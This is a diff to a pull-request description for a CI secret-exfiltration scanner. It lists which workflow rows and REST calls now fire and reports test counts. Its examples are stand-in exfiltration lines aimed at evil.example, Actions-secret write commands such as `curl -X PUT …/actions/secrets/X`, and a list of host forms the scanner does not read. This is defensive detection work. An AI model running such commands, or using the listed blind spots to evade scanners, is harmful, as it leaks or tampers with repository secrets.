@@ -28,6 +28,19 @@ fleet-review criteria `partial`. This PR completes both in
   `nslookup` are now network commands. They fail closed even when the same row
   names a package-host URL.
 
+  A URL on a shell row that names no command
+  (`- run: URL=https://evil.example/x`, on its own or inside a `run: |` block)
+  is now judged by its host. The base read only a row with a non-`echo` command,
+  so it was silent there; at the head `evil.example` fires and
+  `registry.npmjs.org` is silent.
+
+- **Secrets URLs under other schemes.** The direct-REST secret-write check walks
+  URLs under any scheme except `file://` (shell-row arguments and row tokens),
+  so `curl -X PUT ftp://…/repos/o/r/actions/secrets/X` fires and a `curl` GET of
+  the same URL stays silent. A `gh api` endpoint is read by its path under any
+  scheme, as on the base, so
+  `gh api -X PUT file://x/repos/o/r/actions/secrets/X` still fires.
+
 The rule text in `CODING-STANDARDS.md` and its twin in
 `.claude/skills/review-fleet-prs/SKILL.md` describe the new behaviour in the
 same words. Closes #5863.
@@ -97,7 +110,8 @@ flowchart LR
   kept this branch's test file.
   `deno test tests/fleet_review_secret_scan_test.ts` fails type-checking there
   (the scan takes a new `defaultBranch` argument), and with `--no-check` it gave
-  `116 passed | 26 failed`. The failures included:
+  `117 passed | 28 failed` (145 tests; the `gh api` `file://` test passes there,
+  as the base already fired on it). The failures included:
   - `worker/deno/tests/fleet_review_secret_scan_test.ts::"the gate hands the repository's default branch to the scan: a push on Develop is silent there and fires on main"`
   - `worker/deno/tests/fleet_review_secret_scan_test.ts::"a quoted host on a later row of a multi-line call fires"`
   - `worker/deno/tests/fleet_review_secret_scan_test.ts::"a quoted host assigned to a variable fires"`
@@ -118,11 +132,18 @@ flowchart LR
 
   `ssh evil.example` fires as a host-only tool. An unreadable target still fails
   closed. A decoy package-host literal cannot clear a finding, because literals
-  only add findings. The remaining unread forms are a host built at run time
-  (concatenated, read from a file, or an `env:` value) and an unquoted shell
-  assignment (`HOST=evil.example`) passed to an unlisted program. Neither is a
-  literal host in the diff, and the rule text names the run-time form as not
-  read.
+  only add findings.
+
+  The scan does not read every form a host can take, and the list below is not
+  exhaustive. Forms that stay silent at the head include:
+  - a host built at run time (concatenated, read from a file, or an `env:`
+    value), which the rule text names as not read;
+  - an unquoted shell assignment passed to an unlisted program
+    (`HOST=evil.example ./upload.sh`);
+  - a bare quoted argument to an unlisted program
+    (`./upload.sh "evil.example"`).
+
+  The last two are literal hosts in the diff.
 
 ## Acceptance Criteria
 
@@ -251,6 +272,11 @@ flowchart LR
   - call-argument host literals and carried multi-line calls, assigned hosts,
     host-only tools, escaped quotes, decoys, trailing-dot, IPv6, two-letter and
     punycode hosts, non-http schemes, module specifiers and config keys;
+  - a URL on a shell row that names no command (fires for `evil.example`, silent
+    for `registry.npmjs.org`, on a `run:` row and in a `run: |` block);
+  - a non-http secrets URL on a shell row (a `curl -X PUT` or an unlisted
+    program fires; a `curl` GET is silent) and a `gh api` write to a `file://`
+    secrets endpoint (fires, as on the base);
   - one hostile-input case per new pattern.
 - Edited existing expectations: two silent fixtures now read `[main, "main"]`
   instead of `[main, "master"]`.
@@ -261,13 +287,20 @@ flowchart LR
 - The `HOST_TLD punycode label` hostile fixture changed so that it reaches the
   pattern it is named for. Its expectation (silent) is unchanged.
 - Results on the final head:
-  - `./quality.sh < /dev/null` passed, including deno tests, lint, type check,
+  - `./quality.sh < /dev/null` passed on the head before the verifier fixes (the
+    worker re-runs it on this head), including deno tests, lint, type check,
     fmt, markdownlint, semgrep and gitleaks. The gate skipped
     `config integration` and `checkov`.
   - `deno task test:unit` over `fleet_review_secret_scan_test.ts`,
     `secret_exposure_rules_5863_docs_test.ts`,
     `test_startup_code_scanner_test.ts` and
-    `secret_exfiltration_scanner_test.ts`: 200 passed, 0 failed.
+    `secret_exfiltration_scanner_test.ts`: 203 passed, 0 failed
+    (`fleet_review_secret_scan_test.ts` alone: 145 passed).
+  - The three tests added for the pre-PR verifier's findings each failed against
+    the code before the fix (`143 passed | 2 failed` with the `file://` guard
+    back in `urlSecretsPath` and the shell-row walk http-only;
+    `143 passed | 2 failed` with a command-less row not read as code) and pass
+    at the head.
   - Earlier on this branch, `deno task test:unit` over the 22 test files that
     import the scan, `gate.ts`, the start-up scanner or the exfiltration
     scanner: 562 passed, 0 failed.
